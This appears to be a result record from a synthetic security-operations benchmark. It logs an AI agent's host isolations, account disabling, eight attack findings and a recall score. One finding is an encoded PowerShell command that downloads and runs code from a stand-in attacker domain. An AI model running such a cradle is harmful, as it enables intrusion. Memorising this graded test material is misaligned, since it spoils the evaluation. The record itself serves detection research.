+ "episode_wall_s": 330.67,
+ "first_gold_row_step": 2,
+ "containment": [
+  {
+   "step": 9,
+   "tool": "isolate_host",
+   "arg": "WS1"
+  },
+  {
+   "step": 10,
+   "tool": "disable_account",
+   "arg": "jdoe@acme.example"
+  },
+  {
+   "step": 11,
+   "tool": "isolate_host",
+   "arg": "WS2"
+  }
+ ],
+ "final": {
+  "action": "answer",
+  "findings": [
+   {
+    "event_time": "2026-01-08T10:00:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:GetSessionToken (src_ip=203.0.113.7, mfa_present=true, mfa_value=false, aws_region=us-east-1)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T10:05:00Z",
+    "host": "WS1",
+    "process_command_line": "powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHQAZQBsAGUAbQBlAHQAcgB5AC0AcwB5AG4AYwAuAG4AZQB0AC8AcwAnACkA",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T10:08:02Z",
+    "host": "WS1",
+    "process_command_line": "DNS lookup cdn-telemetry-sync.net -> 203.0.113.66 (10:07:50Z) followed by 60 C2 beacons to 203.0.113.66:443/tcp (conn-needle-beacon-00..59)",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T10:30:00Z",
+    "host": "WS1",
+    "process_command_line": "cmd.exe /c whoami /all",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T11:10:00Z",
+    "host": "WS2",
+    "process_command_line": "Remote authentication from WS1 (10.10.1.21) to WS2 (10.10.1.22:3389/tcp) (auth-needle-lateral, conn-needle-lateral)",
+    "user": "jdoe@acme.example"
+   },
+   {
+    "event_time": "2026-01-08T11:20:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "iam:AttachUserPolicy (src_ip=203.0.113.7)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T11:30:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:AssumeRole AdminRole/jdoe-session (src_ip=203.0.113.7, mfa_present=true, mfa_value=false)",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   },
+   {
+    "event_time": "2026-01-08T11:40:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "s3:GetObject x30 on arn:aws:s3:::acme-financials-prod/q3/file_000.xlsx..file_029.xlsx (src_ip=203.0.113.7)",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   }
+  ],
+  "verdict": "malicious"
+ },
+ "score": {
+  "verdict": "malicious",
+  "n_findings": 8,
+  "matched": 5,
+  "k": 6,
+  "recall": 0.8333333333333334,
+  "matched_strict": 5,
+  "recall_strict": 0.8333333333333334,
+  "over_trigger": null,
+  "containment_calls": 3,
+  "containment_before_evidence": false,
+  "silent_wrong": false,
+  "silent_wrong_strict": false,
+  "loud": false
+ },
+ "agy_version": "1.5.26",
+ "agy_models_line": "gemini-4-hydrogen-high\tGemini 4 Hydrogen (High)",
+ "agy_models_checked_at": "2026-12-09T00:07:41-0500",
+ "stratum": "testbed-synthetic",
+ "kind": "positive",
+ "level": 4,
+ "attempt": 1,
+ "seed": 20261208,
+ "manifest_sha256": "750ba1c7a8c037f29124cbd8fbf07d633b2706ab280654bd11fff2732ea51ef5",
+ "seq": 200,
+ "started_at": "2026-12-09T00:07:43-0500"
+}
